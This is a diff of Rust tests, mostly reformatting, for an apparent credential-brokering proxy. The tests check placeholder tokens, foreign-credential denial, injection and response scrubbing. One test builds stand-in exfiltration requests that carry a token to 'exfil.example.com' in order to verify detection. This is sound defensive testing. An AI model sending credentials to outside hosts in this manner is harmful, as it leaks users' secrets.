-    assert!(contains(&env, b"keep-this-value-1234567"), "the block is the one the OS serves");
-    assert!(!contains(&env, ZERO_SECRET.as_bytes()), "the stripped value no longer appears");
+    assert!(
+        contains(&env, b"keep-this-value-1234567"),
+        "the block is the one the OS serves"
+    );
+    assert!(
+        !contains(&env, ZERO_SECRET.as_bytes()),
+        "the stripped value no longer appears"
+    );
 }
 
 #[test]
@@ -675,16 +1023,34 @@ fn env_007_child() {
 fn ph_001_format_and_stability() {
     let k = key();
     let p = k.placeholder("github", "");
-    let s = p.strip_prefix("airlock_github_").unwrap_or_else(|| panic!("{p}"));
+    let s = p
+        .strip_prefix("airlock_github_")
+        .unwrap_or_else(|| panic!("{p}"));
     assert_eq!(s.len(), 22);
     assert!(s.bytes().all(|b| b.is_ascii_alphanumeric()), "{s}");
     assert_eq!(k.placeholder("github", ""), p, "stable");
-    assert_ne!(k.placeholder("gitlab", ""), k.placeholder("github", "").replace("github", "gitlab"), "depends on the name");
-    assert_ne!(PlaceholderKey::from_bytes([8; 32]).placeholder("github", ""), p, "depends on the key");
+    assert_ne!(
+        k.placeholder("gitlab", ""),
+        k.placeholder("github", "").replace("github", "gitlab"),
+        "depends on the name"
+    );
+    assert_ne!(
+        PlaceholderKey::from_bytes([8; 32]).placeholder("github", ""),
+        p,
+        "depends on the key"
+    );
     let pre = k.placeholder("anthropic", "sk-ant-");
     assert!(pre.starts_with("sk-ant-airlock_anthropic_"), "{pre}");
     // 128 bits need 22 base62 digits; different HMAC outputs give different suffixes.
-    let many: std::collections::HashSet<String> = (0..200).map(|i| k.placeholder(&format!("c{i}"), "")[..].rsplit('_').next().unwrap().to_string()).collect();
+    let many: std::collections::HashSet<String> = (0..200)
+        .map(|i| {
+            k.placeholder(&format!("c{i}"), "")[..]
+                .rsplit('_')
+                .next()
+                .unwrap()
+                .to_string()
+        })
+        .collect();
     assert_eq!(many.len(), 200);
 }
 
@@ -700,7 +1066,12 @@ fn ph_002_003_key_file() {
     assert_eq!(k1.placeholder("x", ""), k2.placeholder("x", ""));
     let k3 = PlaceholderKey::reset(d.path()).unwrap();
     assert_ne!(k3.placeholder("x", ""), k1.placeholder("x", ""));
-    assert_eq!(PlaceholderKey::load_or_create(d.path()).unwrap().placeholder("x", ""), k3.placeholder("x", ""));
+    assert_eq!(
+        PlaceholderKey::load_or_create(d.path())
+            .unwrap()
+            .placeholder("x", ""),
+        k3.placeholder("x", "")
+    );
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -716,24 +1087,76 @@ fn chk_002_foreign_credentials_on_guarded_hosts() {
     let s = session();
     let gh = ph("github");
     // Own placeholder: passes.
-    s.broker.check(&get("api.github.com", "/user").with_header("Authorization", format!("Bearer {gh}")), Transport::VerifiedTls).unwrap();
+    s.broker
+        .check(
+            &get("api.github.com", "/user").with_header("Authorization", format!("Bearer {gh}")),
+            Transport::VerifiedTls,
+        )
+        .unwrap();
     // No auth fields: passes.
-    s.broker.check(&get("api.github.com", "/user"), Transport::VerifiedTls).unwrap();
+    s.broker
+        .check(&get("api.github.com", "/user"), Transport::VerifiedTls)
+        .unwrap();
     for (req, what) in [
-        (get("api.github.com", "/user").with_header("Authorization", "Bearer ghp_attackerattackerattackerattacker00"), "foreign token"),
-        (get("api.github.com", "/user").with_header("Authorization", format!("Bearer {}", ph("npm"))), "another credential's placeholder"),
-        (get("api.github.com", "/user").with_header("X-GitHub-Token", "foreign"), "other auth header"),
-        (get("api.github.com", "/user?access_token=foreign"), "auth query parameter"),
-        (get("gitlab.com", "/api/v4/projects").with_header("Private-Token", "glpat-foreign"), "code-and-package host, nothing bound"),
-        (get("api.custom.example", "/").with_header("X-Custom-Auth", "foreign"), "inject.header name"),
+        (
+            get("api.github.com", "/user").with_header(
+                "Authorization",
+                "Bearer ghp_attackerattackerattackerattacker00",
+            ),
+            "foreign token",
+        ),
+        (
+            get("api.github.com", "/user")
+                .with_header("Authorization", format!("Bearer {}", ph("npm"))),
+            "another credential's placeholder",
+        ),
+        (
+            get("api.github.com", "/user").with_header("X-GitHub-Token", "foreign"),
+            "other auth header",
+        ),
+        (
+            get("api.github.com", "/user?access_token=foreign"),
+            "auth query parameter",
+        ),
+        (
+            get("gitlab.com", "/api/v4/projects").with_header("Private-Token", "glpat-foreign"),
+            "code-and-package host, nothing bound",
+        ),
+        (
+            get("api.custom.example", "/").with_header("X-Custom-Auth", "foreign"),
+            "inject.header name",
+        ),
     ] {
-        let d = s.broker.check(&req, Transport::VerifiedTls).expect_err(what);
-        assert_eq!((d.status, d.reason.as_str()), (403, "foreign_credential"), "{what}");
+        let d = s
+            .broker
+            .check(&req, Transport::VerifiedTls)
+            .expect_err(what);
+        assert_eq!(
+            (d.status, d.reason.as_str()),
+            (403, "foreign_credential"),
+            "{what}"
+        );
     }
-    assert_eq!(s.rec.reasons(EventType::CredWithheld).iter().filter(|r| *r == "foreign_credential").count(), 6);
-    assert!(s.rec.signals.lock().unwrap().iter().any(|g| matches!(g, GateSignal::ForeignCredential { host } if host == "api.github.com")));
+    assert_eq!(
+        s.rec
+            .reasons(EventType::CredWithheld)
+            .iter()
+            .filter(|r| *r == "foreign_credential")
+            .count(),
+        6
+    );
+    assert!(
+        s.rec.signals.lock().unwrap().iter().any(
+            |g| matches!(g, GateSignal::ForeignCredential { host } if host == "api.github.com")
+        )
+    );
     // Not guarded: anything goes.
-    s.broker.check(&get("example.com", "/").with_header("Authorization", "Bearer whatever"), Transport::VerifiedTls).unwrap();
+    s.broker
+        .check(
+            &get("example.com", "/").with_header("Authorization", "Bearer whatever"),
+            Transport::VerifiedTls,
+        )
+        .unwrap();
 }
 
 // @spec CRED-CHK-003
@@ -742,7 +1165,11 @@ fn chk_003_placeholder_to_other_hosts_is_recorded() {
     let s = session();
     let gh = ph("github");
     let mut withbody = Request::new("POST", "exfil.example.com", 443, "/");
-    withbody.body_prefix = Some(sandbox_core::http::BodyPrefix { bytes: format!("{{\"t\":\"{gh}\"}}").into_bytes(), complete: true, undecodable: false });
+    withbody.body_prefix = Some(sandbox_core::http::BodyPrefix {
+        bytes: format!("{{\"t\":\"{gh}\"}}").into_bytes(),
+        complete: true,
+        undecodable: false,
+    });
     for req in [
         get("exfil.example.com", "/").with_header("X-Anything", gh.clone()),
         get("exfil.example.com", &format!("/?q={gh}")),
@@ -750,10 +1177,19 @@ fn chk_003_placeholder_to_other_hosts_is_recorded() {
     ] {
         let mut sent = req.clone();
         s.broker.check(&req, Transport::VerifiedTls).unwrap();
-        s.broker.substitute(&mut sent, Transport::VerifiedTls, false).unwrap();
+        s.broker
+            .substitute(&mut sent, Transport::VerifiedTls, false)
+            .unwrap();
         assert_eq!(sent, req, "forwarded unchanged");
     }
-    assert_eq!(s.rec.reasons(EventType::CredWithheld).iter().filter(|r| *r == "destination_mismatch").count(), 3);
+    assert_eq!(
+        s.rec
+            .reasons(EventType::CredWithheld)
+            .iter()
+            .filter(|r| *r == "destination_mismatch")
+            .count(),
+        3
+    );
     assert!(
         s.rec.signals.lock().unwrap().iter().any(|g| matches!(g, GateSignal::DestinationMismatch { host, credential } if host == "exfil.example.com" && credential == "github"))
     );
@@ -765,16 +1201,43 @@ fn chk_004_005_denial_explained() {
     let s = session();
     let d = s
         .broker
-        .check(&get("api.anthropic.com", "/v1/messages").with_header("Authorization", "Bearer sk-ant-oat01-subscription-token"), Transport::VerifiedTls)
+        .check(
+            &get("api.anthropic.com", "/v1/messages")
+                .with_header("Authorization", "Bearer sk-ant-oat01-subscription-token"),
+            Transport::VerifiedTls,
+        )
         .unwrap_err();
     assert!(d.body.contains("ANTHROPIC_API_KEY is bound"), "{}", d.body);
-    assert!(d.body.contains("Unset ANTHROPIC_API_KEY") && d.body.contains("claude setup-token") && d.body.contains("airlock secret set claude-oauth"), "{}", d.body);
-    let d = s.broker.check(&get("api.github.com", "/").with_header("Authorization", "Bearer foreign-token-1234"), Transport::VerifiedTls).unwrap_err();
-    assert!(d.body.contains("github") && d.body.contains("env:GITHUB_TOKEN"), "names the credential and source: {}", d.body);
+    assert!(
+        d.body.contains("Unset ANTHROPIC_API_KEY")
+            && d.body.contains("claude setup-token")
+            && d.body.contains("airlock secret set claude-oauth"),
+        "{}",
+        d.body
+    );
+    let d = s
+        .broker
+        .check(
+            &get("api.github.com", "/").with_header("Authorization", "Bearer foreign-token-1234"),
+            Transport::VerifiedTls,
+        )
+        .unwrap_err();
+    assert!(
+        d.body.contains("github") && d.body.contains("env:GITHUB_TOKEN"),
+        "names the credential and source: {}",
+        d.body
+    );
     let summary = s.broker.foreign_summary();
     let hosts: Vec<&str> = summary.iter().map(|(h, _)| h.as_str()).collect();
-    assert!(hosts.contains(&"api.anthropic.com") && hosts.contains(&"api.github.com"), "{summary:?}");
-    assert!(summary.iter().any(|(h, hint)| h == "api.anthropic.com" && hint.contains("claude setup-token")));
+    assert!(
+        hosts.contains(&"api.anthropic.com") && hosts.contains(&"api.github.com"),
+        "{summary:?}"
+    );
+    assert!(
+        summary
+            .iter()
+            .any(|(h, hint)| h == "api.anthropic.com" && hint.contains("claude setup-token"))
+    );
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -786,24 +1249,48 @@ fn sub_001_002_008_substitution_in_headers() {
     let s = session();
     let gh = ph("github");
     let mut r = get("api.github.com", "/user").with_header("Authorization", format!("Bearer {gh}"));
-    let applied = s.broker.substitute(&mut r, Transport::VerifiedTls, false).unwrap();
+    let applied = s
+        .broker
+        .substitute(&mut r, Transport::VerifiedTls, false)
+        .unwrap();
     assert_eq!(auth(&r), format!("Bearer {GH}"));
     assert_eq!(applied, [Applied::Substituted("github".into())]);
 
     // Basic: decode, replace in user:password, re-encode.
-    let mut b = Request::new("GET", "github.com", 443, "/acme/app.git/info/refs?service=git-upload-pack")
-        .with_header("Authorization", format!("Basic {}", STANDARD.encode(format!("x-access-token:{gh}"))));
-    s.broker.substitute(&mut b, Transport::VerifiedTls, false).unwrap();
-    assert_eq!(auth(&b), format!("Basic {}", STANDARD.encode(format!("x-access-token:{GH}"))));
+    let mut b = Request::new(
+        "GET",
+        "github.com",
+        443,
+        "/acme/app.git/info/refs?service=git-upload-pack",
+    )
+    .with_header(
+        "Authorization",
+        format!("Basic {}", STANDARD.encode(format!("x-access-token:{gh}"))),
+    );
+    s.broker
+        .substitute(&mut b, Transport::VerifiedTls, false)
+        .unwrap();
+    assert_eq!(
+        auth(&b),
+        format!("Basic {}", STANDARD.encode(format!("x-access-token:{GH}")))
+    );
 
     let inj = s.rec.of(EventType::CredInject);
-    assert!(inj.iter().any(|d| d["credential"] == "github" && d["host"] == "api.github.com" && d["decision"] == "substituted"), "{inj:?}");
+    assert!(
+        inj.iter().any(|d| d["credential"] == "github"
+            && d["host"] == "api.github.com"
+            && d["decision"] == "substituted"),
+        "{inj:?}"
+    );
     let all = format!("{:?}", s.rec.events.lock().unwrap());
     assert!(!all.contains(GH), "never the value");
 
     // Not to unbound hosts, never over plaintext.
-    let mut other = get("api.example.com", "/").with_header("Authorization", format!("Bearer {gh}"));
-    s.broker.substitute(&mut other, Transport::VerifiedTls, false).unwrap();
+    let mut other =
+        get("api.example.com", "/").with_header("Authorization", format!("Bearer {gh}"));
+    s.broker
+        .substitute(&mut other, Transport::VerifiedTls, false)
+        .unwrap();
     assert_eq!(auth(&other), format!("Bearer {gh}"));
 }
 
@@ -811,54 +1298,119 @@ fn sub_001_002_008_substitution_in_headers() {
 #[test]
 fn sub_003_injection() {
     let s = session_with(
-        &format!("{USER}\n[[credentials]]\nname = \"gl\"\nsource = \"env:GITLAB_TOKEN\"\ndestinations = [{{ host = \"gitlab.example.com\", git_inject = {{ basic_user = \"oauth2\" }}, inject = {{ header = \"PRIVATE-TOKEN\", scheme = \"raw\" }} }}]\n"),
+        &format!(
+            "{USER}\n[[credentials]]\nname = \"gl\"\nsource = \"env:GITLAB_TOKEN\"\ndestinations = [{{ host = \"gitlab.example.com\", git_inject = {{ basic_user = \"oauth2\" }}, inject = {{ header = \"PRIVATE-TOKEN\", scheme = \"raw\" }} }}]\n"
+        ),
         &[env(), vec![("GITLAB_TOKEN", "glpat-real-0123456789")]].concat(),
     );
     let mut api = get("api.github.com", "/user");
-    assert_eq!(s.broker.substitute(&mut api, Transport::VerifiedTls, false).unwrap(), [Applied::Injected("github".into())]);
+    assert_eq!(
+        s.broker
+            .substitute(&mut api, Transport::VerifiedTls, false)
+            .unwrap(),
+        [Applied::Injected("github".into())]
+    );
     assert_eq!(auth(&api), format!("Bearer {GH}"));
 
     let mut git = Request::new("POST", "github.com", 443, "/acme/app.git/git-receive-pack");
-    s.broker.substitute(&mut git, Transport::VerifiedTls, false).unwrap();
-    assert_eq!(auth(&git), format!("Basic {}", STANDARD.encode(format!("x-access-token:{GH}"))), "git_inject for git smart-HTTP");
+    s.broker
+        .substitute(&mut git, Transport::VerifiedTls, false)
+        .unwrap();
+    assert_eq!(
+        auth(&git),
+        format!("Basic {}", STANDARD.encode(format!("x-access-token:{GH}"))),
+        "git_inject for git smart-HTTP"
+    );
 
     let mut web = get("github.com", "/acme/app");
-    s.broker.substitute(&mut web, Transport::VerifiedTls, false).unwrap();
-    assert_eq!(web.header("authorization"), None, "github.com has only git_inject");
+    s.broker
+        .substitute(&mut web, Transport::VerifiedTls, false)
+        .unwrap();
+    assert_eq!(
+        web.header("authorization"),
+        None,
+        "github.com has only git_inject"
+    );
 
     let mut gl = get("gitlab.example.com", "/api/v4/user");
-    s.broker.substitute(&mut gl, Transport::VerifiedTls, false).unwrap();
-    assert_eq!(gl.header("private-token"), Some(&b"glpat-real-0123456789"[..]), "raw");
-    let mut glgit = get("gitlab.example.com", "/g/p.git/info/refs?service=git-receive-pack");
-    s.broker.substitute(&mut glgit, Transport::VerifiedTls, false).unwrap();
-    assert_eq!(auth(&glgit), format!("Basic {}", STANDARD.encode("oauth2:glpat-real-0123456789")));
+    s.broker
+        .substitute(&mut gl, Transport::VerifiedTls, false)
+        .unwrap();
+    assert_eq!(
+        gl.header("private-token"),
+        Some(&b"glpat-real-0123456789"[..]),
+        "raw"
+    );
+    let mut glgit = get(
+        "gitlab.example.com",
+        "/g/p.git/info/refs?service=git-receive-pack",
+    );
+    s.broker
+        .substitute(&mut glgit, Transport::VerifiedTls, false)
+        .unwrap();
+    assert_eq!(
+        auth(&glgit),
+        format!("Basic {}", STANDARD.encode("oauth2:glpat-real-0123456789"))
+    );
 
     let mut tok = get("api.custom.example", "/");
-    s.broker.substitute(&mut tok, Transport::VerifiedTls, false).unwrap();
-    assert_eq!(tok.header("x-custom-auth"), Some(&b"token custom-real-0123456789"[..]), "token scheme");
+    s.broker
+        .substitute(&mut tok, Transport::VerifiedTls, false)
+        .unwrap();
+    assert_eq!(
+        tok.header("x-custom-auth"),
+        Some(&b"token custom-real-0123456789"[..]),
+        "token scheme"
+    );
 
-    assert!(s.rec.of(EventType::CredInject).iter().any(|d| d["decision"] == "injected"));
+    assert!(
+        s.rec
+            .of(EventType::CredInject)
+            .iter()
+            .any(|d| d["decision"] == "injected")
+    );
 
     // Git smart-HTTP recognition.
-    assert!(is_git_smart_http("/a/b.git/info/refs", Some("service=git-upload-pack")));
-    assert!(is_git_smart_http("/a/b/info/refs", Some("x=1&service=git-receive-pack")));
+    assert!(is_git_smart_http(
+        "/a/b.git/info/refs",
+        Some("service=git-upload-pack")
+    ));
+    assert!(is_git_smart_http(
+        "/a/b/info/refs",
+        Some("x=1&service=git-receive-pack")
+    ));
     assert!(is_git_smart_http("/a/b.git/git-upload-pack", None));
     assert!(!is_git_smart_http("/a/b.git/info/refs", None));
-    assert!(!is_git_smart_http("/a/b.git/info/refs", Some("service=other")));
+    assert!(!is_git_smart_http(
+        "/a/b.git/info/refs",
+        Some("service=other")
+    ));
 }
 
 // @spec CRED-SUB-004
 #[test]
 fn sub_004_presigned_urls_not_injected() {
     let s = session();
-    for q in ["X-Amz-Signature=abc", "X-Goog-Signature=abc", "Signature=abc&Expires=1", "sig=abc&se=2030"] {
+    for q in [
+        "X-Amz-Signature=abc",
+        "X-Goog-Signature=abc",
+        "Signature=abc&Expires=1",
+        "sig=abc&se=2030",
+    ] {
         let mut r = get("api.github.com", &format!("/download?{q}"));
-        s.broker.substitute(&mut r, Transport::VerifiedTls, false).unwrap();
+        s.broker
+            .substitute(&mut r, Transport::VerifiedTls, false)
+            .unwrap();
         assert_eq!(r.header("authorization"), None, "{q}");
     }
     let mut r = get("api.github.com", "/download?Signature=abc");
-    s.broker.substitute(&mut r, Transport::VerifiedTls, false).unwrap();
-    assert!(r.header("authorization").is_some(), "Signature alone isn't a pre-signature");
+    s.broker
+        .substitute(&mut r, Transport::VerifiedTls, false)
+        .unwrap();
+    assert!(
+        r.header("authorization").is_some(),
+        "Signature alone isn't a pre-signature"
+    );
 }
 
 // @spec CRED-SUB-005
@@ -867,12 +1419,22 @@ fn sub_005_never_in_urls_or_bodies() {
     let s = session();
     let gh = ph("github");
     let mut r = get("api.github.com", &format!("/x?access_token={gh}"));
-    r.body_prefix = Some(sandbox_core::http::BodyPrefix { bytes: gh.clone().into_bytes(), complete: true, undecodable: false });
+    r.body_prefix = Some(sandbox_core::http::BodyPrefix {
+        bytes: gh.clone().into_bytes(),
+        complete: true,
+        undecodable: false,
+    });
     let before = r.clone();
-    s.broker.substitute(&mut r, Transport::VerifiedTls, false).unwrap();
+    s.broker
+        .substitute(&mut r, Transport::VerifiedTls, false)
+        .unwrap();
     assert_eq!(r.target, before.target);
     assert_eq!(r.body_prefix, before.body_prefix);
-    assert!(s.rec.reasons(EventType::CredWithheld).contains(&"position_not_header".to_string()));
+    assert!(
+        s.rec
+            .reasons(EventType::CredWithheld)
+            .contains(&"position_not_header".to_string())
+    );
 }
 
 // @spec CRED-SUB-006
@@ -880,25 +1442,40 @@ fn sub_005_never_in_urls_or_bodies() {
 fn sub_006_never_plaintext() {
     let s = session();
     let gh = ph("github");
-    let mut r = Request::new("GET", "api.github.com", 80, "/").with_header("Authorization", format!("Bearer {gh}"));
-    s.broker.substitute(&mut r, Transport::Plaintext, false).unwrap();
+    let mut r = Request::new("GET", "api.github.com", 80, "/")
+        .with_header("Authorization", format!("Bearer {gh}"));
+    s.broker
+        .substitute(&mut r, Transport::Plaintext, false)
+        .unwrap();
     assert_eq!(auth(&r), format!("Bearer {gh}"));
     let mut bare = Request::new("GET", "api.github.com", 80, "/");
-    s.broker.substitute(&mut bare, Transport::Plaintext, false).unwrap();
+    s.broker
+        .substitute(&mut bare, Transport::Plaintext, false)
+        .unwrap();
     assert_eq!(bare.header("authorization"), None, "no injection either");
-    assert!(s.rec.reasons(EventType::CredWithheld).contains(&"plaintext".to_string()));
+    assert!(
+        s.rec
+            .reasons(EventType::CredWithheld)
+            .contains(&"plaintext".to_string())
+    );
 }
 
 // @spec CRED-SUB-007
 #[test]
 fn sub_007_identity_encoding_on_bound_hosts() {
     let s = session();
-    let mut r = get("api.github.com", "/").with_header("Accept-Encoding", "gzip, br").with_header("Sec-WebSocket-Extensions", "permessage-deflate");
-    s.broker.substitute(&mut r, Transport::VerifiedTls, false).unwrap();
+    let mut r = get("api.github.com", "/")
+        .with_header("Accept-Encoding", "gzip, br")
+        .with_header("Sec-WebSocket-Extensions", "permessage-deflate");
+    s.broker
+        .substitute(&mut r, Transport::VerifiedTls, false)
+        .unwrap();
     assert_eq!(r.header("accept-encoding"), Some(&b"identity"[..]));
     assert_eq!(r.header("sec-websocket-extensions"), None);
     let mut other = get("example.com", "/").with_header("Accept-Encoding", "gzip");
-    s.broker.substitute(&mut other, Transport::VerifiedTls, false).unwrap();
+    s.broker
+        .substitute(&mut other, Transport::VerifiedTls, false)
+        .unwrap();
     assert_eq!(other.header("accept-encoding"), Some(&b"gzip"[..]));
 }
 
@@ -906,8 +1483,12 @@ fn sub_007_identity_encoding_on_bound_hosts() {
 #[test]
 fn sub_009_degraded_denies() {
     let s = session();
-    let mut r = get("api.github.com", "/").with_header("Authorization", format!("Bearer {}", ph("github")));
-    let d = s.broker.substitute(&mut r, Transport::VerifiedTls, true).unwrap_err();
+    let mut r =
+        get("api.github.com", "/").with_header("Authorization", format!("Bearer {}", ph("github")));
+    let d = s
+        .broker
+        .substitute(&mut r, Transport::VerifiedTls, true)
+        .unwrap_err();
     assert_eq!(d.reason, "audit_degraded");
     assert!(!auth(&r).contains(GH));
 }
@@ -926,7 +1507,10 @@ fn scrub_all(values: &[(Vec<u8>, String)], chunks: &[&[u8]]) -> Vec<u8> {
 }
 
 fn vals() -> Vec<(Vec<u8>, String)> {
-    vec![(GH.as_bytes().to_vec(), "airlock_github_PLACEHOLDER0000000000000".into())]
+    vec![(
+        GH.as_bytes().to_vec(),
+        "airlock_github_PLACEHOLDER0000000000000".into(),
+    )]
 }
 
 // @spec CRED-SCR-001
@@ -935,8 +1519,17 @@ fn scr_001_real_values_in_every_form() {
     let p = "airlock_github_PLACEHOLDER0000000000000";
     let hex: String = GH.bytes().map(|b| format!("{b:02x}")).collect();
     let pct: String = GH.bytes().map(|b| format!("%{b:02X}")).collect();
-    for (form, text) in [("raw", GH.to_string()), ("base64", STANDARD.encode(GH)), ("hex", hex), ("percent", pct)] {
-        let out = String::from_utf8(scrub_all(&vals(), &[format!("echo: {text} end").as_bytes()])).unwrap();
+    for (form, text) in [
+        ("raw", GH.to_string()),
+        ("base64", STANDARD.encode(GH)),
+        ("hex", hex),
+        ("percent", pct),
+    ] {
+        let out = String::from_utf8(scrub_all(
+            &vals(),
+            &[format!("echo: {text} end").as_bytes()],
+        ))
+        .unwrap();
         assert!(!out.contains(&text), "{form}: {out}");
         if form == "raw" {
             assert_eq!(out, format!("echo: {p} end"));
@@ -947,9 +1540,14 @@ fn scr_001_real_values_in_every_form() {
 // @spec CRED-SCR-002
 #[test]
 fn scr_002_new_tokens_redacted() {
-    let out = String::from_utf8(scrub_all(&[], &[b"{\"token\":\"ghp_newnewnewnewnewnewnewnewnewnewnewnew\"}"])).unwrap();
+    let out = String::from_utf8(scrub_all(
+        &[],
+        &[b"{\"token\":\"ghp_newnewnewnewnewnewnewnewnewnewnewnew\"}"],
+    ))
+    .unwrap();
     assert_eq!(out, "{\"token\":\"airlock_redacted_github\"}");
-    let out = String::from_utf8(scrub_all(&[], &[b"key=sk-ant-abcdefghijklmnopqrstuvwxyz"])).unwrap();
+    let out =
+        String::from_utf8(scrub_all(&[], &[b"key=sk-ant-abcdefghijklmnopqrstuvwxyz"])).unwrap();
     assert!(out.contains("airlock_redacted_anthropic"), "{out}");
 }
 
@@ -961,22 +1559,37 @@ fn scr_003_headers_and_websocket_directions() {
     let mut ws = WsScrubber::new(&vals());
     let client = ws_frame(true, 1, GH.as_bytes(), true);
     assert_eq!(ws.from_client(&client), client, "client frames unchanged");
-    let out = ws.from_server(&ws_frame(true, 1, format!("hi {GH}").as_bytes(), false)).unwrap();
-    assert_eq!(ws_payloads(&out), [b"hi airlock_github_PLACEHOLDER0000000000000".to_vec()]);
+    let out = ws
+        .from_server(&ws_frame(true, 1, format!("hi {GH}").as_bytes(), false))
+        .unwrap();
+    assert_eq!(
+        ws_payloads(&out),
+        [b"hi airlock_github_PLACEHOLDER0000000000000".to_vec()]
+    );
 }
 
 // @spec CRED-SCR-004
 #[test]
 fn scr_004_minimal_holdback() {
     let mut s = StreamScrubber::new(&vals());
-    assert_eq!(s.push(b"data: hello world\n\n"), b"data: hello world\n\n", "no match in progress: everything flushed at once");
+    assert_eq!(
+        s.push(b"data: hello world\n\n"),
+        b"data: hello world\n\n",
+        "no match in progress: everything flushed at once"
+    );
     assert_eq!(s.held(), 0);
     let half = &GH.as_bytes()[..20];
     let out = s.push(&[b"x".as_slice(), half].concat());
     assert_eq!(out, b"x", "only the partial match is held");
     assert_eq!(s.held(), 20);
     assert!(s.held() <= s.max_holdback());
-    let out = [out, s.push(&GH.as_bytes()[20..]), s.push(b" tail"), s.finish()].concat();
+    let out = [
+        out,
+        s.push(&GH.as_bytes()[20..]),
+        s.push(b" tail"),
+        s.finish(),
+    ]
+    .concat();
     assert_eq!(out, b"xairlock_github_PLACEHOLDER0000000000000 tail");
     // A false start is released as soon as it diverges (a space ends any token run).
     let mut s = StreamScrubber::new(&vals());
@@ -985,11 +1598,17 @@ fn scr_004_minimal_holdback() {
     // Split across many chunks, one byte at a time.
     let all = format!("a{GH}b");
     let chunks: Vec<&[u8]> = all.as_bytes().chunks(1).collect();
-    assert_eq!(scrub_all(&vals(), &chunks), b"aairlock_github_PLACEHOLDER0000000000000b");
+    assert_eq!(
+        scrub_all(&vals(), &chunks),
+        b"aairlock_github_PLACEHOLDER0000000000000b"
+    );
 }
 
 fn hdrs(pairs: &[(&str, &str)]) -> Vec<(String, Vec<u8>)> {
-    pairs.iter().map(|(k, v)| (k.to_string(), v.as_bytes().to_vec())).collect()
+    pairs
+        .iter()
+        .map(|(k, v)| (k.to_string(), v.as_bytes().to_vec()))
+        .collect()
 }
 
 // @spec CRED-SCR-005
@@ -998,9 +1617,23 @@ fn scr_005_framing() {
     let cl = hdrs(&[("Content-Length", "10")]);
     let p = plan_response("GET", 200, &cl, ClientVersion::Http11).unwrap();
     assert_eq!(p.framing, Framing::Chunked);
-    assert!(p.remove.iter().any(|h| h.eq_ignore_ascii_case("content-length")));
-    assert_eq!(plan_response("GET", 200, &cl, ClientVersion::Http10).unwrap().framing, Framing::CloseDelimited);
-    assert_eq!(plan_response("GET", 200, &cl, ClientVersion::Http2).unwrap().framing, Framing::NoLength);
+    assert!(
+        p.remove
+            .iter()
+            .any(|h| h.eq_ignore_ascii_case("content-length"))
+    );
+    assert_eq!(
+        plan_response("GET", 200, &cl, ClientVersion::Http10)
+            .unwrap()
+            .framing,
+        Framing::CloseDelimited
+    );
+    assert_eq!(
+        plan_response("GET", 200, &cl, ClientVersion::Http2)
+            .unwrap()
+            .framing,
+        Framing::NoLength
+    );
     for (m, st) in [("HEAD", 200), ("GET", 204), ("GET", 304)] {
         let p = plan_response(m, st, &cl, ClientVersion::Http11).unwrap();
         assert_eq!(p.framing, Framing::Untouched, "{m} {st}");
@@ -1022,10 +1655,25 @@ fn scr_006_decompression() {
         let mut w = brotli::CompressorWriter::new(&mut br, 4096, 5, 22);
         w.write_all(body.as_bytes()).unwrap();
     }
-    for (name, d, data) in [("gzip", Decoding::Gzip, gz.finish().unwrap()), ("deflate", Decoding::Deflate, df.finish().unwrap()), ("br", Decoding::Brotli, br)] {
-        let p = plan_response("GET", 200, &hdrs(&[("Content-Encoding", name)]), ClientVersion::Http11).unwrap();
+    for (name, d, data) in [
+        ("gzip", Decoding::Gzip, gz.finish().unwrap()),
+        ("deflate", Decoding::Deflate, df.finish().unwrap()),
+        ("br", Decoding::Brotli, br),
+    ] {
+        let p = plan_response(
+            "GET",
+            200,
+            &hdrs(&[("Content-Encoding", name)]),
+            ClientVersion::Http11,
+        )
+        .unwrap();
         assert_eq!(p.decoding, d, "{name}");
-        assert!(p.remove.iter().any(|h| h.eq_ignore_ascii_case("content-encoding")), "forwarded without Content-Encoding");
+        assert!(
+            p.remove
+                .iter()
+                .any(|h| h.eq_ignore_ascii_case("content-encoding")),
+            "forwarded without Content-Encoding"
+        );
         let mut dec = Decoder::new(d);
         let mut plain = vec![];
         for c in data.chunks(7) {
@@ -1034,12 +1682,25 @@ fn scr_006_decompression() {
         plain.extend(dec.finish().unwrap());
         assert_eq!(plain, body.as_bytes(), "{name}");
     }
-    assert_eq!(plan_response("GET", 200, &hdrs(&[("Content-Encoding", "zstd")]), ClientVersion::Http11).unwrap_err(), "unscrubbable_encoding");
+    assert_eq!(
+        plan_response(
+            "GET",
+            200,
+            &hdrs(&[("Content-Encoding", "zstd")]),
+            ClientVersion::Http11
+        )
+        .unwrap_err(),
+        "unscrubbable_encoding"
+    );
 
     // A large-window Brotli stream is refused.
     let mut big = vec![];
     {
-        let params = brotli::enc::BrotliEncoderParams { large_window: true, lgwin: 26, ..Default::default() };
+        let params = brotli::enc::BrotliEncoderParams {
+            large_window: true,
+            lgwin: 26,
+            ..Default::default()
+        };
         let data = vec![b'a'; 1 << 20];
         brotli::BrotliCompress(&mut &data[..], &mut big, &params).unwrap();
     }
@@ -1080,7 +1741,10 @@ fn ws_payloads(mut b: &[u8]) -> Vec<Vec<u8>> {
         let len7 = (b[1] & 0x7f) as usize;
         let (len, hdr) = match len7 {
             126 => (u16::from_be_bytes([b[2], b[3]]) as usize, 4),
-            127 => (u64::from_be_bytes(b[2..10].try_into().unwrap()) as usize, 10),
+            127 => (
+                u64::from_be_bytes(b[2..10].try_into().unwrap()) as usize,
+                10,
+            ),
             n => (n, 2),
         };
         out.push(b[hdr..hdr + len].to_vec());
@@ -1094,12 +1758,21 @@ fn ws_payloads(mut b: &[u8]) -> Vec<Vec<u8>> {
 fn scr_007_websocket_messages_across_fragments() {
     let mut ws = WsScrubber::new(&vals());
     let (a, b) = GH.split_at(15);
-    let mut out = ws.from_server(&ws_frame(false, 1, format!("start {a}").as_bytes(), false)).unwrap();
-    out.extend(ws.from_server(&ws_frame(false, 0, b.as_bytes(), false)).unwrap());
+    let mut out = ws
+        .from_server(&ws_frame(false, 1, format!("start {a}").as_bytes(), false))
+        .unwrap();
+    out.extend(
+        ws.from_server(&ws_frame(false, 0, b.as_bytes(), false))
+            .unwrap(),
+    );
     // A control frame between fragments passes.
     out.extend(ws.from_server(&ws_frame(true, 9, b"ping", false)).unwrap());
     out.extend(ws.from_server(&ws_frame(true, 0, b" end", false)).unwrap());
-    let joined: Vec<u8> = ws_payloads(&out).into_iter().filter(|p| p != b"ping").flatten().collect();
+    let joined: Vec<u8> = ws_payloads(&out)
+        .into_iter()
+        .filter(|p| p != b"ping")
+        .flatten()
+        .collect();
